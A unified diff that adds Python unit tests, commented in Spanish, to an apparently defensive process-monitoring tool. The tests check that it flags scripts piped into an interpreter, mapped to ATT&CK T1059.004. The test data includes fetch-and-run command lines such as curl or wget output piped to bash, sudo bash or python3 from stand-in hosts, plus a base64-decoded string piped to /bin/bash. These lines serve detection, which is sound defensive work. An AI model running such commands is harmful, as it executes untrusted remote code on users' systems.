@@ -183,3 +183,40 @@ class OneOffUnitSecrets(unittest.TestCase):
         self.assertEqual([(f["kind"], f["sev"], f["target"]["unit"]) for f in got],
                          [("sensitive_read", "high", "run-u42.service")])     # una vez; cron, no
         self.assertIn("systemd-run", got[0]["detail"])
+
+
+class Piped(unittest.TestCase):
+    """Atomic Red Team T1059.004 «Command-Line Interface» (`curl … | bash`) y «Obfuscated command line scripts»
+    (`echo … | base64 -d | /bin/bash`): el intérprete lee su entrada; la línea de su padre lo delata."""
+
+    def setUp(self):
+        p = mock.patch.object(procring, "package_manager", lambda pid: False)
+        p.start()
+        self.addCleanup(p.stop)
+
+    def test_una_descarga_o_lo_decodificado_por_una_tuberia(self):
+        for title in ("sh -c curl -sS https://x.example/echo-art-fish.sh | bash",
+                      "/bin/sh -c wget --quiet -O - https://x.example/a.sh | sudo bash -s",
+                      "sh -c echo -n aWQ= | base64 -d |/bin/bash",
+                      "bash -c curl -fsSL http://203.0.113.9/k.py | python3"):
+            exe = "/usr/bin/python3" if title.endswith("python3") else "/usr/bin/bash"
+            got = execwatch.writable_script(ev([os.path.basename(exe)], exe=exe, parent_title=title))
+            self.assertTrue(got and got.startswith("| "), title)
+
+    def test_lo_que_no_es_eso(self):
+        for title in ("sh -c curl -s https://x.example/health > /dev/null; bash /usr/local/bin/ok.sh",
+                      "sh -c echo hola | bash", "sh -c cat /etc/motd | bash", ""):
+            self.assertIsNone(execwatch.writable_script(ev(["bash"], parent_title=title)), title)
+        self.assertIsNone(execwatch.writable_script(ev(["bash", "-c", "id"],
+                                                       parent_title="sh -c curl x | bash -c id")))
+
+    def test_se_aprende_aparte_y_el_hallazgo_lo_dice(self):
+        e = ev(["bash"], unit="system.slice/agent.service", script="| sh -c curl https://x | bash")
+        self.assertEqual(profile._script_key(e), "|bash")
+        s = {"unit": "agent.service", "status": "watching", "exec_until": (NOW - timedelta(days=1)).isoformat(),
+             "execs": [], "writable_scripts": ["bash"]}
+        self.assertFalse(profile._writable_script_known(s, e, NOW, {}))   # /tmp aprendido no vale para la tubería
+        f = profile._exec_finding(e, "tmp_script")
+        self.assertEqual(f["sev"], "high")
+        self.assertIn("curl https://x | bash", f["detail"])
+        self.assertEqual(attack.technique_ids("unexpected_exec", f["target"]), ["T1059.004"])
